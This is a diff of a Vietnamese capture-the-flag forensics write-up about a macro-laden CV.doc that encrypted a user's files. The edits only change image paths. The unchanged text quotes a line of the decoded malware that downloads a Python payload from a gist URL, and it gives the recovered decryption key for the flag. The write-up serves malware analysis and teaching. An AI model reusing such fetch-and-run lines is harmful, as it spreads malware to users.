@@ -1,7 +1,7 @@
 ## Recruitment
 Chúng ta có một file zip chứa file python dump và các tệp của người dùng.
 
-![](forensics/assets/20261213184633.png)
+![](./assets/20261213184633.png)
 
 Có thể thấy rằng các tệp trong thư mục 'Importance' đã bị mã hóa với đuôi là '.enc,' cùng với một file note.txt.
 
@@ -13,30 +13,30 @@ Kiểm tra thư mục Desktop, ta thấy một tệp có vẻ là hồ sơ, vớ
 
 Vì vậy ta chép dữ liệu vào một tệp, giải mã base64 rồi giải nén file ZIP
 
-![](forensics/assets/20261213191818.png)
+![](./assets/20261213191818.png)
 
 Có vẻ người dùng đã bị nhiễm mã độc sau khi nhấn “Enable Content” trong file CV.doc.
 
 Ta dùng VirusTotal để xác định loại mã độc trong file đó:
 
-![](forensics/assets/20261213192229.png)
+![](./assets/20261213192229.png)
 
 Từ đây ta tìm kiếm trên google về 'downloader.heur2/w97m'
 
-![](forensics/assets/20261213192342.png)
+![](./assets/20261213192342.png)
 
 Đây là một loại mã độc trong macro của file DOC. Tìm hiểu thêm trên google, ta có thể dùng oletools toolkit để phân tích các loại file này.
 
-![](forensics/assets/20261213192913.png)
+![](./assets/20261213192913.png)
 
   
 Lệnh này lấy code từ 'https://gist.githubusercontent.com/erin2483921/2236f261401a73a2439f3686e4fb6687/raw'
 
-![](forensics/assets/20261213193255.png)
+![](./assets/20261213193255.png)
 
 Sử dụng cyberchef để giải mã, ta tìm được script của mã độc
 
-![](forensics/assets/20261213193348.png)
+![](./assets/20261213193348.png)
 
 '''
 $url = 'https://gist.githubusercontent.com/erin2483921/b088f0ed0f7e366f76565290fb7576de/raw/update.py'
@@ -176,13 +176,13 @@ mà marker là `'\xAA\xBB\xCC\xDD\xEE\xFF\x11\x22'`
 
 ta sẽ tìm marker trong file dump
 
-![](forensics/assets/20261213212110.png)
+![](./assets/20261213212110.png)
 
 Vì KEY length là 32 nên KEY cho mỗi file sẽ là 32 bytes trước chuỗi 'AA BB CC DD EE FF 11 22'
 
 => KEY của flag.txt:
 
-![](forensics/assets/20261213212331.png)
+![](./assets/20261213212331.png)
 
 '0xC4 0x98 0x50 0xC3 0xB6 0x8F 0xB2 0x5F 0x6B 0x92 0xAD 0x41 0x4F 0xA0 0x99 0xA4 0xE2 0x37 0xAB 0x30 0xBC 0xA0 0xD0 0xA6 0x19 0x83 0x69 0x97 0x10 0x00 0x86 0x22'
 
